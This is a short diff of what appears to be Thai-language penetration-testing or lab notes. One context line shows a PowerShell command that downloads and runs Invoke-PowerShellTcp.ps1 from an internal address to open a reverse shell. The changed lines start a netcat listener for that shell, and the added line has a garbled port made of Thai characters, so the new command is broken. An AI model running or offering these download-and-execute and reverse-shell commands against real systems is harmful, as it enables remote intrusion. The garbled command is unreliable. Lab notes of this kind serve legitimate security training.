@@ -39,7 +39,7 @@ powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicP
 
 เปิด listening รอ revshell
 ```powershell 
-.\nc64.exe -lvnp 8888
+.\nc.exe -lvnp ภภ-
 ```
 ![[Pasted image 20260823173834.png]]
 
